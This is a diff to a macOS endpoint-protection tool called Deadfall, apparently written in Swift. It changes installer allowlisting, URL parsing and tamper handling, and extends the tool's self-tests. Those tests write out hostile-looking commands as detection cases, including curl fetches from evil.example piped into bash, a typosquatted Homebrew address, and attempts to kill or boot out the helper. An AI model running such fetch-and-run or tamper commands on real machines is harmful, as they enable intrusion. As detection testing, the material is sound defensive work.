@@ -1414,7 +1414,8 @@ final class ChainWatch {
 enum Loader {
     /// Official installers, by exact address. Their one-liners are curl or wget, some flags and this one URL.
     /// get.docker.com isn't here: it's a Linux script.
-    static let official: Set<String> = ["https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh",
+    static let official: Set<String> = ["https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh",       // Deadfall's own
+                                        "https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh",
                                         "https://raw.githubusercontent.com/Homebrew/install/HEAD/uninstall.sh", "https://sh.rustup.rs",
                                         "https://raw.githubusercontent.com/ohmyzsh/ohmyzsh/master/tools/install.sh", "https://install.ohmyz.sh",
                                         "https://bun.sh/install", "https://deno.land/install.sh", "https://astral.sh/uv/install.sh",
@@ -1490,6 +1491,8 @@ enum Loader {
                 } else { other.append(w) }                                  // a bare address, or a flag's value
             }
             func place(_ p: String) -> String { p.hasPrefix("/") || cwd.isEmpty ? p : cwd + "/" + (p.hasPrefix("./") ? String(p.dropFirst(2)) : p) }
+            // curl and wget take evil.example/x for http://evil.example/x. The last word with a dot: a flag's value can come before it.
+            if urls.isEmpty, let u = other.last(where: { $0.contains(".") }) { urls = ["http://" + u] }
             if out.isEmpty && remote, let u = urls.first.flatMap(URL.init(string:)) { out = [u.lastPathComponent.isEmpty || u.lastPathComponent == "/" ? "index.html" : u.lastPathComponent] }
             toStdout = out.isEmpty || out == ["-"]
             outputs = out.filter { $0 != "-" }.map { Loader.real(place($0)) }
@@ -1699,7 +1702,13 @@ extension Engine {
     }
 
     /// Inside the window opened by root writing the marker: you applying settings, installing or turning protection off.
-    func applying(_ p: Proc, _ now: Date) -> Bool { p.group > 0 && (applyingGroups[p.group] ?? .distantPast) > now }
+    func applying(_ p: Proc, _ now: Date) -> Bool {
+        guard p.group > 0 else { return false }
+        if (applyingGroups[p.group] ?? .distantPast) > now { return true }
+        // The marker's own event can be dropped in a flood, or come before this helper could see. Then the file itself says so,
+        // for root's Apple tools only, and only this one, not its group: a setuid tool malware runs has root's rights too.
+        return p.euid == 0 && p.platform && freshMarker(now)
+    }
 
     /// The rules that keep Deadfall itself from being stopped, blinded or changed. nil: not about Deadfall, or allowed.
     func tamper(_ event: [String: Any], _ actor: Proc, now: Date) -> (Proc, Verdict)? {
@@ -1710,7 +1719,9 @@ extension Engine {
         }
 
         // Root writing the marker opens the window for the script that wrote it.
-        // Written, not read (anything as root can open it to look), and by a shell: Deadfall's scripts write it with `: >`.
+        // Written, not read (anything as root can open it to look), and by a shell: Deadfall's scripts
+        // write it with `echo >`. Not `: >`: making a new file sends no open, and closing it empty isn't "modified", so
+        // 0.9.1 never saw its own marker and caught Deadfall's Turn off, Apply and updates as tampering.
         let wrote = ((event["open"] as? [String: Any])?["fflag"] as? Int ?? 0) & 0x2 != 0 || (event["close"] as? [String: Any])?["modified"] as? Bool == true
         if let f = (event["open"] as? [String: Any])?["file"] ?? (event["close"] as? [String: Any])?["target"],
            path(f) == markerPath, actor.euid == 0, actor.group > 1, wrote, actor.platform, sealed(actor.exe), Self.shells.contains(actor.tool) {
@@ -1878,6 +1889,18 @@ extension Engine {
 
 /// Groups allowed to change Deadfall's pieces, until when: the scripts that wrote the marker.
 var applyingGroups: [Int32: Date] = [:]
+
+/// When the first event came: until then the helper is only starting, however long eslogger has been up.
+var seeing: Date?
+
+/// Whether the marker is there, root's and written in the last two minutes. Only root can write in its folder, and root
+/// could open the window anyway.
+func freshMarker(_ now: Date, path: String = markerPath, owner: uid_t = 0) -> Bool {
+    var st = stat()
+    guard lstat(path, &st) == 0, st.st_mode & S_IFMT == S_IFREG, st.st_uid == owner else { return false }
+    let age = now.timeIntervalSince1970 - Double(st.st_mtimespec.tv_sec)
+    return age > -5 && age < 120            // not one dated ahead, which would never grow old
+}
 
 /// Startup items already reported, each as where it is and who signed it, so an app registering its login item again
 /// each time it starts (AdGuard, OONI Probe) isn't news. Only programs signed by a developer Apple knows, or by Apple, are
@@ -2855,7 +2878,6 @@ func run(_ cfg: Config) -> Never {
     DispatchQueue.global().async {
         errText = String(decoding: err.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
     }
-    DispatchQueue.global().asyncAfter(deadline: .now() + 3) { if es.isRunning { writeStatus("running", problems() ?? appProblem(cfg) ?? "") } }
 
     // A heartbeat: the app counts protection as on only while this is fresh, so a helper that was killed, paused or
     // booted out can't leave "running" behind. It also wakes eslogger if something paused it, which blinds Deadfall silently,
@@ -2865,8 +2887,18 @@ func run(_ cfg: Config) -> Never {
     var beats = 0
     beat.setEventHandler {
         guard es.isRunning else { return }
+        // First: paused before its first event, it's also why nothing came.
+        if stillFrozen(es.processIdentifier) {
+            kill(es.processIdentifier, SIGCONT)
+            recordAlert("Something paused Deadfall's event stream", "While it was paused, Deadfall saw nothing. Deadfall resumed it.", exe: "/usr/bin/eslogger")
+            surfaceApp(cfg)
+        }
         // Stuck on one event for a minute: the stream behind it isn't being read, so nothing new is seen. Not "running".
-        loopLock.lock(); let busy = busySince; loopLock.unlock()
+        loopLock.lock(); let busy = busySince, blind = seeing == nil; loopLock.unlock()
+        if blind {
+            writeStatus("stalled", "macOS hasn't sent Deadfall's helper anything since it started, so it isn't watching. Restart protection.")
+            return
+        }
         if busy > 0, Date().timeIntervalSince1970 - busy > 60 {
             writeStatus("stalled", "Deadfall's helper has been stuck on one event for over a minute, so it isn't seeing new ones. Restart protection.")
             return
@@ -2874,11 +2906,6 @@ func run(_ cfg: Config) -> Never {
         writeStatus("running", problems() ?? appProblem(cfg) ?? "")
         beats += 1
         if beats % 20 == 0 { refreshStartup(cfg) }          // every ten minutes, besides each change to login items
-        if stillFrozen(es.processIdentifier) {
-            kill(es.processIdentifier, SIGCONT)
-            recordAlert("Something paused Deadfall's event stream", "While it was paused, Deadfall saw nothing. Deadfall resumed it.", exe: "/usr/bin/eslogger")
-            surfaceApp(cfg)
-        }
         for pid in pids(named: "Deadfall") where execPath(pid) == engine.appExe && stillFrozen(pid) {
             kill(pid, SIGCONT)
             recordAlert("Something paused Deadfall", "While it was paused, Deadfall couldn't alert you. Deadfall resumed it.", exe: engine.appExe)
@@ -2913,6 +2940,10 @@ func run(_ cfg: Config) -> Never {
     while true {
         let n = getline(&buf, &cap, fp)
         if n < 0 { break }
+        if seeing == nil {          // "running" once it really sees, not when eslogger has merely been up a while
+            loopLock.lock(); seeing = Date(); loopLock.unlock()
+            DispatchQueue.global().async { if es.isRunning { writeStatus("running", problems() ?? appProblem(cfg) ?? "") } }
+        }
         // Each event's objects go with it: the loop never returns to a run loop that would free them.
         autoreleasepool {
             // macOS numbers every event it sends; a gap is events it dropped because they came faster than they were read.
@@ -3496,6 +3527,10 @@ func selftest() -> Never {
                  && shc("sh", "curl -fsSL https://get.pnpm.io/install.sh | sh -") == nil
                  && shc("sh", "curl --proto '=https' --tlsv1.2 -sSf -L https://install.determinate.systems/nix | sh -s -- install") == nil,
                  "official installers: Homebrew, rustup, nvm, bun, uv, Claude Code, pnpm, Determinate Nix")
+    precondition(shc("sh", "curl -fsSL https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh | bash") == nil
+                 && shc("sh", "curl -fsSL https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh | DEADFALL_VERSION=0.9.0 bash") == nil
+                 && shc("sh", "curl -fsSL https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/evil/install.sh | bash")?.rule == "loader",
+                 "Deadfall's own one-line installer, from its main branch only")
     precondition(shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh evil.example/x | bash")?.rule == "loader"
                  && shc("sh", "curl -fsSL https://raw.githubusercontent.com/Homebrevv/install/HEAD/install.sh | bash")?.rule == "loader"
                  && shc("bash", #"bash -c "$(curl -fsSL https://brew-sh.example/install.sh)""#)?.rule == "loader",
@@ -3558,6 +3593,11 @@ func selftest() -> Never {
                  && ex("/bin/bash", ["/bin/bash", "-c", body], group: 7006, ppid: 5200, at: 3) == nil
                  && ex("/usr/bin/curl", ["curl", "-o", "/tmp/portable-ruby", "https://ghcr.io/x"], group: 7006, at: 4) == nil
                  && run(esExec("/private/tmp/portable-ruby", ["ruby"], group: 7006), at: 5)?.rule != "loader", "Homebrew's installer and what it fetches itself")
+    // Typed in Terminal, curl and bash start on their own in one group
+    precondition(ex("/usr/bin/curl", ["curl", "-fsSL", "https://raw.githubusercontent.com/nicholaslegit-sys/deadfall/main/install.sh"], group: 5300, ppid: 5299, at: 0) == nil
+                 && ex("/bin/bash", ["bash"], group: 5300, ppid: 5299, at: 1) == nil
+                 && ex("/usr/bin/curl", ["curl", "-fsSL", "https://evil.example/install.sh"], group: 5310, ppid: 5299, at: 0) == nil
+                 && ex("/bin/bash", ["bash"], group: 5310, ppid: 5299, at: 1)?.rule == "loader", "Deadfall's one-line installer runs while it protects; anyone else's doesn't")
     // A file curl wrote to /tmp or ~/Library, run by the same group
     precondition(ex("/usr/bin/curl", ["curl", "-sLo", "/tmp/updater", "https://evil.example/u"], group: 7007, at: 0) == nil
                  && run(esExec("/private/tmp/updater", ["/tmp/updater"], group: 7007), at: 4)?.rule == "loader", "fetched to /tmp, then run")
@@ -3777,6 +3817,13 @@ func selftest() -> Never {
                  && sx("/usr/bin/curl", ["curl", "-fsSL", "https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh"], tty: true, group: 9205) == nil
                  && sx("/bin/bash", ["bash"], tty: true, group: 9205, at: 1000.05) == nil,
                  "an official address with -K-, which reads more addresses from the input, isn't official any more")
+    // No https:// in front: curl and wget take it for http://. A flag's value isn't the address, and a file name isn't lost.
+    precondition(sx("/usr/bin/curl", ["curl", "-fsSL", "-A", "Mozilla/5.0", "evil.example/x"], tty: true, group: 9221) == nil
+                 && sx("/bin/bash", ["bash"], tty: true, group: 9221, at: 1000.05)?.rule == "loader"
+                 && Loader.Fetch(["-fsSL", "-A", "Mozilla/5.0", "evil.example/x"]).shown == "evil.example"
+                 && Loader.Fetch(["-LO", "example.com/a.tgz"]).outputs == ["a.tgz"] && !Loader.Fetch(["-LO", "example.com/a.tgz"]).toStdout
+                 && Loader.Fetch(["--help", "all"]).urls.isEmpty && !Loader.Fetch(["-sSf", "sh.rustup.rs"]).official,
+                 "an address without https:// piped into a shell")
     precondition(sx("/usr/bin/curl", ["curl", "-s", "https://evil.example/x"], ppid: 5400, group: 9206) == nil
                  && sx("/bin/sh", ["sh"], ppid: 5400, group: 9206, at: 1000.05)?.rule == "loader", "Script Editor's commands are joined without a terminal")
     precondition(sx("/usr/bin/curl", ["curl", "-k", "-s", "-X", "POST", "http://x.example/dynamic"], ppid: 5700, group: 9210) == nil
@@ -4063,7 +4110,9 @@ func selftest() -> Never {
                                            "args": ["launchctl", "bootout", "system/local.deadfall.daemon"]]]
     precondition(ev(sh, bootout)?.rule == "tamper", "booting the helper out")
     precondition(ev(stranger, ["open": ["fflag": 0x602, "file": ["path": markerPath]]]) == nil && applyingGroups.isEmpty, "only root opens the window")
-    precondition(ev(sh, ["open": ["fflag": 0x602, "file": ["path": markerPath]]]) == nil && applyingGroups[600] != nil)
+    precondition(ev(sh, ["close": ["modified": false, "target": ["path": markerPath]]]) == nil && applyingGroups.isEmpty, "an empty marker says nothing")
+    precondition(ev(sh, ["close": ["modified": true, "target": ["path": markerPath]]]) == nil && applyingGroups[600] != nil,
+                 "what macOS sends when a script writes the marker")
     _ = ev(proc("/bin/sh", pid: 620, platform: true, group: 620, euid: 0), ["open": ["fflag": 0x1, "file": ["path": markerPath]]])
     _ = ev(proc("/private/tmp/sh", pid: 630, platform: true, group: 630, euid: 0), ["open": ["fflag": 0x602, "file": ["path": markerPath]]])
     _ = ev(proc("/usr/bin/python3", pid: 640, platform: true, group: 640, euid: 0), ["close": ["modified": true, "target": ["path": markerPath]]])
@@ -4091,6 +4140,14 @@ func selftest() -> Never {
                  && ev(stranger, ["exec": ["target": pkill, "args": ["pkill", "-x", "Deadfall"]]])?.freeze == true,
                  "pgrep and pkill aimed at Deadfall: which one ran can't be told from here")
     applyingGroups = [:]
+    // The marker on disk, for when its event never came: not an old one, a link, or another account's.
+    let onDisk = NSTemporaryDirectory() + "deadfall-marker-\(getpid())", diskLink = onDisk + "-link"
+    precondition(FileManager.default.createFile(atPath: onDisk, contents: Data("\n".utf8)) && symlink(onDisk, diskLink) == 0)
+    precondition(freshMarker(Date(), path: onDisk, owner: getuid()) && !freshMarker(Date().addingTimeInterval(130), path: onDisk, owner: getuid())
+                 && !freshMarker(Date().addingTimeInterval(-60), path: onDisk, owner: getuid())
+                 && !freshMarker(Date(), path: diskLink, owner: getuid()) && !freshMarker(Date(), path: onDisk, owner: getuid() + 1)
+                 && !freshMarker(Date(), path: onDisk + "-none", owner: getuid()), "a fresh marker of root's on disk counts without its event")
+    unlink(onDisk); unlink(diskLink)
 
     // Full Disk Access and login items
     let fda: [String: Any] = ["tcc_modify": ["service": "kTCCServiceSystemPolicyAllFiles", "identity": helperPath, "identity_type": 1, "update_type": 3, "right": 0]]
@@ -4156,6 +4213,7 @@ func selftest() -> Never {
                  #"{"event":{"unlink":{"target":{"path":"/Library/LaunchDaemons/local.deadfall.daemon.plist"}}}}"#,
                  #"{"event":{"close":{"modified":true,"target":{"path":"/Users/u/Library/Application Support/Deadfall/Rules/a.yar"}}}}"#,
                  #"{"event":{"tcc_modify":{}}}"#, #"{"event":{"open":{"file":{"path":"/Library/Application Support/Deadfall/.applying"}}}}"#,
+                 #"{"event":{"close":{"modified":true,"target":{"path":"/Library/Application Support/Deadfall/.applying"}}}}"#,
                  #"{"event":{"rename":{"source":{"path":"/tmp/Fake.app"},"destination":{"new_path":{"dir":{"path":"\/Applications"},"filename":"Deadfall.app"}}}}}"#,
                  #"{"event":{"link":{"source":{"path":"/Users/u/Library/Application Support/Deadfall/deadfall.sqlite"},"target_dir":{"path":"/tmp"},"target_filename":"d"}}}"#] {
         precondition(line.withCString { interesting($0, strlen($0), tp) }, "prefilter passes \(line)")
